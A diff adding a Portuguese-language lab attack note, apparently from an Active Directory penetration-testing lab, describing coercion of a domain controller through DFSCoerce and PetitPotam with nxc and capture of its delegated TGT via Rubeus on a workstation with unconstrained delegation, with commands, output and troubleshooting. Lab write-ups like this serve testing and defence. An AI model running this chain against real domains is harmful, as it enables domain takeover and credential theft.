@@ -1,0 +1,30 @@
+AT-06 — Delegação sem restrições: coação do DC e captura do TGT
+Kali (192.168.64.7) -> DC01 (192.168.64.10) -> WS01 (192.168.64.5)
+Admin na WS01 obtido pela cadeia: adm.ti (AT-03) -> membro de Admins-TI -> admin local da WS01.
+Janela de tempo (WET = UTC): captura/coação ~2026-11-29 19:10–19:12
+
+Pre-requisitos confirmados:
+  - WS01$ de confianca para delegacao (unconstrained) — VULN-005:
+      nxc ldap ... --trusted-for-delegation  ->  WS01$ (e DC01$, normal num DC)
+  - Rubeus na WS01 a correr como SYSTEM (tarefa agendada), a vigiar novos TGTs.
+
+Coacao (a partir do Kali), a obrigar o DC a autenticar-se na WS01:
+  $ nxc smb 192.168.64.10 -u adm.ti -p '********' -M coerce_plus -o LISTENER=WS01.ribeira.test
+  COERCE_PLUS  DC01  VULNERABLE, DFSCoerce     -> Exploit Success (netdfs\NetrDfsAddStdRoot)
+  COERCE_PLUS  DC01  VULNERABLE, PetitPotam    -> Exploit Success (efsrpc\EfsRpcAddUsersToFile)
+
+Captura (Rubeus monitor, na WS01):
+  User   : DC01$@RIBEIRA.TEST
+  Flags  : name_canonicalize, pre_authent, renewable, forwarded, forwardable
+  Base64EncodedTicket : ********  (TGT do DC — segredo maximo, nao entra no repo)
+
+O flag "forwarded" confirma que e o TGT delegado: a WS01, por ter delegacao sem restricoes,
+guardou o bilhete do proprio Controlador de Dominio quando este se autenticou.
+
+NOTA DE TROUBLESHOOTING (lição importante):
+  As primeiras coacoes diziam "Exploit Success" mas nada era capturado. Diagnostico:
+   1) O monitor tem de correr como SYSTEM (nao chega admin) para ler a sessao do DC01$.
+   2) O verdadeiro bloqueio: a FIREWALL da WS01 recusava a ligacao de entrada do DC
+      (nenhum evento 4624 do DC01$). "Exploit success" do lado da coacao nao basta —
+      a vitima tem mesmo de conseguir ligar-se ao host com delegacao.
+  Depois de abrir a firewall da WS01 (alteracao de laboratorio), o DC01$ aterrou e o TGT foi capturado.
